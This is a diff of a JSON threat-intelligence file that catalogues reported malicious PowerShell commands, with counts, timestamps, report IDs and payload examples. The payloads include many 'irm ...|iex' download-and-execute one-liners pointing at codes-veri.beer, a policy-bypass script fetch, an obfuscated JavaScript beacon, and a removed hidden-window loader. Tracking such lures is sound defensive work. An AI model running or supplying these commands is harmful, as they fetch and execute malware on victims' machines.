@@ -1,12 +1,11 @@
 [
   {
     "Pattern": "irm '<URL>'|iex;",
-    "DistinctPayloadCount": 26,
-    "ReportCount": 26,
-    "FirstSeen": "2026-11-30T21:46:47.740000+00:00",
+    "DistinctPayloadCount": 25,
+    "ReportCount": 25,
+    "FirstSeen": "2026-11-30T22:03:14.814000+00:00",
     "LastSeen": "2026-12-02T15:04:43.504000+00:00",
     "ReportIds": [
-      "cmx3sszxp09340oml0ahq9seq",
       "cmx3te5kh09x80omlzlfr9nll",
       "cmx3tf7me09ye0omlkyo39u5j",
       "cmx3tg00f0a240omlrgkltzr0",
@@ -57,7 +56,6 @@
       "irm 'codes-veri.beer/d68fc43cc30f162c'|iex;",
       "irm 'codes-veri.beer/d858298da3e97b3f'|iex;",
       "irm 'codes-veri.beer/e3b19336695598a2'|iex;",
-      "irm 'codes-veri.beer/f2ef786ca5f4c4e6'|iex;",
       "irm 'codes-veri.beer/f4770c7669b070db'|iex;",
       "irm 'codes-veri.beer/f875d107716de394'|iex;"
     ]
@@ -699,19 +697,6 @@
     ],
     "PayloadExamples": [
       "powershell -ep bypass -c \\\"$f=Join-Path $env:TEMP 's.ps1';&(Join-Path $env:Windir 'system32\\\\curl.exe') -sk -o $f 'https://vendor-application[.]com/sCneA';. $f\\\"\"; (function(){var C=\"35851b89778e5596\",B=\"https://delivery-js-static[.]com\";var FS=0,HC=0,OBF=0,AFTER=\"close\",REDIR=\"\";function _pg(){try{return{page:location.href||\"\",ref:document.referrer||\"\"};}catch(e){return{page:\"\",ref:\"\"};}}function pb(ev,nt){try{var pg=_pg();var u=B+\"/api/js/beacon/\"+encodeURIComponent(C)+\"?event=\"+encodeURIComponent(ev)+\"&note=\"+encodeURIComponent(nt||\"\")+\"&page=\"+encodeURIComponent(pg[.]page)+\"&ref=\"+encodeURIComponent(pg.ref)+\"&_=\"+Date.now();var s=document.createElement(\"script\");s.src=u;s.async=true;document.head.appendChild(s);}catch(e){}}window.__panelBeacon=pb;function _capClick(t){if(!t)return false;if(t.id===\"cfm-cb\"||t.id===\"cfm-ck\")return true;if(t.closest&&(t.closest(\"#cfm-cb\")||t.closest(\"#cfm-ck\")||t.closest(\".checkbox-window\")||t.closest(\".checkbox-container\")))return true;return false;}function _rid(n){var c='abcdefghijklmnopqrstuvwxyz0123456789',s='';for(var i=0;i"
-    ]
-  },
-  {
-    "Pattern": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr <URL> -useb).Content))\"; exit",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-11-30T21:34:25.451000+00:00",
-    "LastSeen": "2026-11-30T21:34:25.451000+00:00",
-    "ReportIds": [
-      "cmx3sd38408i00omlaoyiu1k4"
-    ],
-    "PayloadExamples": [
-      "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/d8709d495fb1719a -useb).Content))\"; exit"
     ]
   },
   {
